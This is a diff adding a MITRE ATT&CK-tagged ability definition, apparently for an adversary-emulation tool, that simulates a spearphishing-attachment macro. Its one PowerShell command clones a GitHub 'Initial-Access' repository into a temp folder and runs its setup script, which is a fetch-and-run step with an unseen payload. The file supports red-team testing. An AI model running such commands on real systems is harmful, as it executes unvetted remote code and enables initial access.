@@ -1,0 +1,14 @@
+id: req-t1566-001
+name: T1566.001 Spearphishing Attachment Setup
+description: Simulates the extracted VBA macro text from a malicious Word document attachment.
+tactic: initial-access
+technique_id: T1566.001
+technique_name: Phishing
+sub_technique: Spearphishing Attachment
+tag: mitre
+executors:
+- name: psh
+  platform: windows
+  command: if(Test-Path "$env:TEMP\IA_Repo"){Remove-Item -Recurse -Force "$env:TEMP\IA_Repo"}; git clone https://github.com/hacktifytechnologies/Initial-Access.git "$env:TEMP\IA_Repo"; & "$env:TEMP\IA_Repo\T1566.001-Spearphishing_Attachment\setup.ps1"
+  payloads: []
+  parsers: []
